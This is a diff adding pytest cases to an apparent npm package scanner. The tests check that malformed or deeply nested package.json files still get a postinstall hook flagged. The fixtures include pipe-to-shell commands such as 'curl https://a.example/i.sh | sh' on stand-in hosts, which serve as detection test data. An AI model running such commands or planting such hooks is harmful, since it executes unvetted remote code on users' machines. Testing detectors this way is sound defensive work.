@@ -70,6 +70,27 @@ def test_ordinary_hooks_stay_quiet(scanner, tmp_path, scripts):
     assert found(scan(scanner, tmp_path, "pkg/package.json", pkg(**scripts))) == []
 
 
+DEEP = b"[" * 100000, b"]" * 100000
+
+
+@pytest.mark.parametrize("more", [b"1" * 5000, DEEP[0] + DEEP[1], b'{"a]": "\\"[", "b": ' + DEEP[0] + b'"]"' + DEEP[1] + b"}",
+                                  b'"\xff\xed\xa0\x80"'], ids=["number", "nested", "brackets", "broken"])
+@pytest.mark.parametrize("begin", [b"{", b"\xef\xbb\xbf \n{"])
+def test_json_that_python_does_not_read(more, begin):
+    """npm does."""
+    data = begin + b'"x": ' + more + b", " + pkg(postinstall="curl https://a.example/i.sh | sh")[1:]
+    for data in (data, data.replace(b'"scripts"', b'"\\u0073cripts"')):
+        assert [f.severity for f in packages.package_json_findings(data)] == [4]
+
+
+def test_deep_json_without_what_is_deep():
+    deep = "[" * 8 + '{"a": [1, "]"], "b": "x"}' + "]" * 8
+    text = '{"x": ' + "[" * 100000 + "]" * 100000 + ', "y": ' + deep + ', "z": "[[", "n": 1}'
+    assert packages._json(text) == {"x": [[[[[[[[[0]]]]]]]]], "y": json.loads(deep.replace('[1, "]"]', "0")), "z": "[[", "n": 1}
+    for damaged in ('{"x": ' + "[" * 100000, "[" * 100000 + '"', "]" * 100000, "{", ""):
+        assert packages._json(damaged) is None
+
+
 def test_other_json_named_differently_is_ignored(scanner, tmp_path):
     rep = scan(scanner, tmp_path, "pkg/config.json", pkg(postinstall="curl https://files.example.net | sh"))
     assert found(rep) == []
